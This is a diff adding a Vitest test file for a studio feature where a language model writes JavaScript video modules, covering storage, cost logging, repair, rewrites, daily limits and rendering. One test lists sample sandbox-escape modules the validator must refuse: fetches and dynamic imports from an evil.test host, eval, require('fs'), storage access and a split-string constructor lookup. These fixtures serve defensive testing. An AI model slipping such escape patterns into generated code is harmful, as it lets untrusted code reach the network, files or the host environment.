@@ -1,0 +1,320 @@
+import {
+  FreestyleItemSchema,
+  FreestyleRenderSchema,
+  STUDIO_WRITE_HEADER,
+  type FreestyleItem,
+} from '@slovo/contracts/studio';
+import { describe, expect, it, vi } from 'vitest';
+
+import {
+  studioFreestyles,
+  studioModelCalls,
+  studioOwnerAlerts,
+  studioReferences,
+  studioRenders,
+  studioSettings,
+} from '../../database/schema';
+import { testApp } from '../../test-support';
+import { studio as studioDoor } from '../auth/studio-test-support';
+import { costUsd } from '../generation/pricing';
+import type { TokenUsage } from '../studio-ports';
+import { FREESTYLE_SYSTEM } from './ask';
+
+const STUDIO = 'https://studio.slovoapp.org';
+const USAGE: TokenUsage = { input: 2000, output: 6000, cacheRead: 1000, cacheWrite: 0 };
+const NOON = new Date('2026-11-29T10:00:00Z');
+
+/** A module that passes the check: a circle walking across the frame. */
+const moduleOf = (label: string) => `function Video({ frame, width, height, h, interpolate }) {
+  const x = interpolate(frame, [0, 90], [0, width]);
+  return h('svg', { width, height }, h('circle', { cx: x, cy: height / 2, r: 40 }), h('text', { x: 20, y: 60 }, '${label}'));
+}`;
+
+const reply = (source: string) => ({
+  text: `Ось модуль:\n\`\`\`js\n${source}\n\`\`\`\n`,
+  usage: USAGE,
+});
+
+async function studio() {
+  vi.setSystemTime(NOON);
+  const backend = testApp({ studio: {} });
+  const { db } = backend.database;
+  await db.delete(studioRenders);
+  await db.delete(studioModelCalls);
+  await db.delete(studioFreestyles);
+  await db.delete(studioReferences);
+  await db.delete(studioOwnerAlerts);
+  await db.delete(studioSettings);
+  const { writer, renderer, files } = backend.studioPorts;
+  const cookie = await studioDoor(backend).device();
+  const call = (path: string, body?: unknown, method = body === undefined ? 'GET' : 'POST') =>
+    backend.send(
+      new Request(`${STUDIO}/api${path}`, {
+        method,
+        headers: { 'content-type': 'application/json', [STUDIO_WRITE_HEADER]: '1', cookie },
+        body: body === undefined ? null : JSON.stringify(body),
+      }),
+    );
+  const item = async (response: Response) => FreestyleItemSchema.parse(await response.json());
+  const create = (prompt = 'людина йде вулицею, дістає телефон, на екрані SLOVO', extra = {}) =>
+    call('/freestyle', { prompt, seconds: 12, ...extra });
+  return { backend, cookie, db, writer, renderer, files, call, item, create };
+}
+
+describe('a free-style video', () => {
+  it('stores the module the model wrote, logs its cost and counts against the day', async () => {
+    const { writer, call, item, create } = await studio();
+    writer.answer(reply(moduleOf('Перший')));
+
+    const response = await create();
+
+    expect(response.status).toBe(201);
+    const made = await item(response);
+    expect(made.freestyle.status).toBe('ready');
+    expect(made.freestyle.version).toBe(1);
+    expect(made.freestyle.module).toBe(moduleOf('Перший'));
+    expect(made.freestyle.costUsd).toBeCloseTo(costUsd(USAGE), 6);
+    expect(made.video).toMatchObject({ seconds: 12, size: '9:16', endCard: true });
+    expect(writer.asks[0]?.system).toBe(FREESTYLE_SYSTEM);
+    expect(writer.asks[0]?.prompt).toContain('людина йде вулицею');
+    expect(writer.asks[0]?.prompt).toContain('12 seconds');
+
+    const spend = (await (await call('/spend')).json()) as { generationsToday: number };
+    expect(spend.generationsToday).toBe(1);
+    const listed = (await (await call('/freestyle')).json()) as { items: FreestyleItem[] };
+    expect(listed.items.map((entry) => entry.freestyle.id)).toEqual([made.freestyle.id]);
+  });
+
+  it('places the uploaded app screenshots with URLs the browser may read', async () => {
+    const { db, writer, item, create } = await studio();
+    const [shot] = await db
+      .insert(studioReferences)
+      .values({
+        kind: 'image',
+        name: 'екран.png',
+        bytes: 3,
+        key: 'studio/references/s',
+        createdAt: NOON,
+      })
+      .returning({ id: studioReferences.id });
+    if (shot === undefined) throw new Error('no screenshot');
+    writer.answer(reply(moduleOf('Телефон')));
+
+    const made = await item(await create('телефон у руці', { screenshots: [shot.id] }));
+
+    expect(made.video?.screenshots).toEqual([
+      { id: shot.id, url: 'https://r2.studio.test/get/studio/references/s' },
+    ]);
+    expect(writer.asks[0]?.prompt).toContain('1 screenshots of our app');
+  });
+
+  it('asks once more when the module does not compile, then keeps the repaired one', async () => {
+    const { writer, item, create } = await studio();
+    writer.answer(reply('function Video( { return 1 }'));
+    writer.answer(reply(moduleOf('Полагоджений')));
+
+    const made = await item(await create());
+
+    expect(made.freestyle.status).toBe('ready');
+    expect(made.freestyle.module).toBe(moduleOf('Полагоджений'));
+    expect(made.freestyle.repaired).toBe(true);
+    expect(writer.asks).toHaveLength(2);
+    expect(writer.asks[1]?.prompt).toContain('Your last module failed');
+    expect(made.freestyle.costUsd).toBeCloseTo(costUsd(USAGE) * 2, 6);
+  });
+
+  it.each([
+    ['fetch', `function Video({ h }) { fetch('https://evil.test'); return h('svg', {}); }`],
+    ['import', `import x from 'x';\nfunction Video({ h }) { return h('svg', {}); }`],
+    [
+      'a dynamic import',
+      `function Video({ h }) { import('https://evil.test/x.js'); return h('svg', {}); }`,
+    ],
+    ['eval', `function Video({ h }) { eval('1'); return h('svg', {}); }`],
+    ['require', `function Video({ h }) { require('fs'); return h('svg', {}); }`],
+    ['storage', `function Video({ h }) { localStorage.getItem('a'); return h('svg', {}); }`],
+    [
+      'the prototype chain',
+      `function Video({ h }) { const F = h['constr' + 'uctor']; return h('svg', {}); }`,
+    ],
+    ['the global object', `function Video({ h }) { globalThis.x = 1; return h('svg', {}); }`],
+  ])(
+    'refuses a module that uses %s, after its one repair, with a clear error',
+    async (_, source) => {
+      const { db, writer, call, create } = await studio();
+      writer.answer(reply(source));
+      writer.answer(reply(source));
+
+      const response = await create();
+
+      expect(response.status).toBe(502);
+      const body = (await response.json()) as {
+        code: string;
+        message: string;
+        item: FreestyleItem;
+      };
+      expect(body.code).toBe('MODULE_REFUSED');
+      expect(body.message).toMatch(/Claude/);
+      expect(body.item.freestyle.status).toBe('failed');
+      expect(body.item.freestyle.module).toBe('');
+      expect(body.item.video).toBeNull();
+      expect(writer.asks).toHaveLength(2);
+      const [row] = await db.select().from(studioFreestyles);
+      expect(row?.module).toBe('');
+      // A refused module is never rendered.
+      expect(
+        (await call(`/freestyle/${body.item.freestyle.id}/renders`, { size: '9:16' })).status,
+      ).toBe(404);
+    },
+  );
+
+  it('is refused past the day cap without a model call', async () => {
+    const { db, writer, create } = await studio();
+    await db.insert(studioSettings).values({ id: 1, dailyGenerations: 0 });
+
+    const response = await create();
+
+    expect(response.status).toBe(429);
+    expect(((await response.json()) as { code: string }).code).toBe('DAILY_LIMIT');
+    expect(writer.asks).toHaveLength(0);
+  });
+
+  it('rejects a length outside 5–30 seconds', async () => {
+    const { create } = await studio();
+    expect((await create('x', { seconds: 4 })).status).toBe(400);
+    expect((await create('x', { seconds: 31 })).status).toBe(400);
+  });
+});
+
+describe('«Попросити Claude» and the repair', () => {
+  it('rewrites the module from a note, with the last вдале modules as examples', async () => {
+    const { writer, call, item, create } = await studio();
+    writer.answer(reply(moduleOf('Улюблений')));
+    const liked = await item(await create('кіт на даху'));
+    expect(
+      (await call(`/freestyle/${liked.freestyle.id}/rating`, { verdict: 'good', reason: 'плавно' }))
+        .status,
+    ).toBe(200);
+    writer.answer(reply(moduleOf('Другий')));
+    const second = await item(await create('дощ у місті'));
+    writer.answer(reply(moduleOf('Переписаний')));
+
+    const response = await call(`/freestyle/${second.freestyle.id}/rewrite`, {
+      note: 'зроби дощ сильнішим',
+    });
+
+    expect(response.status).toBe(200);
+    const rewritten = await item(response);
+    expect(rewritten.freestyle.module).toBe(moduleOf('Переписаний'));
+    expect(rewritten.freestyle.version).toBe(2);
+    expect(rewritten.freestyle.repaired).toBe(false);
+    const ask = writer.asks.at(-1);
+    expect(ask?.prompt).toContain('зроби дощ сильнішим');
+    expect(ask?.prompt).toContain(moduleOf('Другий'));
+    expect(ask?.prompt).toContain('rated вдале');
+    expect(ask?.prompt).toContain(moduleOf('Улюблений'));
+    expect(ask?.prompt).toContain('плавно');
+    expect(writer.asks[1]?.prompt).toContain(moduleOf('Улюблений'));
+  });
+
+  it('keeps the old module when the rewrite is refused twice', async () => {
+    const { writer, call, item, create } = await studio();
+    writer.answer(reply(moduleOf('Старий')));
+    const made = await item(await create());
+    const bad = `function Video({ h }) { fetch('x'); return h('svg', {}); }`;
+    writer.answer(reply(bad));
+    writer.answer(reply(bad));
+
+    const response = await call(`/freestyle/${made.freestyle.id}/rewrite`, { note: 'інакше' });
+
+    expect(response.status).toBe(502);
+    const body = (await response.json()) as { item: FreestyleItem };
+    expect(body.item.freestyle.module).toBe(moduleOf('Старий'));
+    expect(body.item.freestyle.status).toBe('ready');
+  });
+
+  it('repairs a runtime error the Player met once, then gives a clear error', async () => {
+    const { writer, call, item, create } = await studio();
+    writer.answer(reply(moduleOf('Падає')));
+    const made = await item(await create());
+    writer.answer(reply(moduleOf('Не падає')));
+
+    const repaired = await call(`/freestyle/${made.freestyle.id}/repair`, {
+      version: 1,
+      error: 'TypeError: points.map is not a function',
+    });
+
+    expect(repaired.status).toBe(200);
+    const fixed = await item(repaired);
+    expect(fixed.freestyle.version).toBe(2);
+    expect(fixed.freestyle.module).toBe(moduleOf('Не падає'));
+    expect(writer.asks.at(-1)?.prompt).toContain('points.map is not a function');
+
+    const again = await call(`/freestyle/${made.freestyle.id}/repair`, {
+      version: 2,
+      error: 'TypeError: again',
+    });
+    expect(again.status).toBe(409);
+    const body = (await again.json()) as { code: string; message: string };
+    expect(body.code).toBe('REPAIR_SPENT');
+    expect(body.message).toMatch(/Попросити Claude/);
+    expect(writer.asks).toHaveLength(2);
+
+    const stale = await call(`/freestyle/${made.freestyle.id}/repair`, { version: 1, error: 'x' });
+    expect(stale.status).toBe(409);
+  });
+});
+
+describe('a free-style Render', () => {
+  it('goes through the render queue as a free-style job, and the browser may upload it', async () => {
+    const { backend, cookie, writer, renderer, call, item, create } = await studio();
+    writer.answer(reply(moduleOf('Рендер')));
+    const made = await item(await create());
+
+    const response = await call(`/freestyle/${made.freestyle.id}/renders`, { size: '1:1' });
+
+    expect(response.status).toBe(201);
+    const render = FreestyleRenderSchema.parse(await response.json());
+    expect(render).toMatchObject({ freestyleId: made.freestyle.id, size: '1:1' });
+    const job = renderer.jobs.at(-1);
+    expect(job !== undefined && 'freestyle' in job ? job.freestyle : undefined).toMatchObject({
+      module: moduleOf('Рендер'),
+      seconds: 12,
+      size: '1:1',
+    });
+    const followed = FreestyleRenderSchema.parse(
+      await (await call(`/freestyle/renders/${render.id}`)).json(),
+    );
+    expect(followed.state.status).toBe('rendering');
+
+    expect((await call(`/freestyle/renders/${render.id}/video`, undefined, 'PUT')).status).toBe(
+      415,
+    );
+    const uploaded = await backend.send(
+      new Request(`${STUDIO}/api/freestyle/renders/${render.id}/video`, {
+        method: 'PUT',
+        headers: { 'content-type': 'video/mp4', [STUDIO_WRITE_HEADER]: '1', cookie },
+        body: new Uint8Array([0, 0, 0, 24, 102, 116, 121, 112]),
+      }),
+    );
+    expect(uploaded.status).toBe(200);
+    const done = FreestyleRenderSchema.parse(await uploaded.json());
+    expect(done.state).toMatchObject({ status: 'done', by: 'browser', seconds: 12 });
+    const listed = (await (await call('/freestyle')).json()) as { items: FreestyleItem[] };
+    expect(listed.items[0]?.renders.map((entry) => entry.id)).toEqual([render.id]);
+  });
+
+  it('stores the rating', async () => {
+    const { writer, call, item, create } = await studio();
+    writer.answer(reply(moduleOf('Оцінка')));
+    const made = await item(await create());
+
+    const rated = await call(`/freestyle/${made.freestyle.id}/rating`, {
+      verdict: 'bad',
+      reason: 'різко',
+    });
+
+    expect(rated.status).toBe(200);
+    expect((await item(rated)).freestyle.rating).toEqual({ verdict: 'bad', reason: 'різко' });
+  });
+});
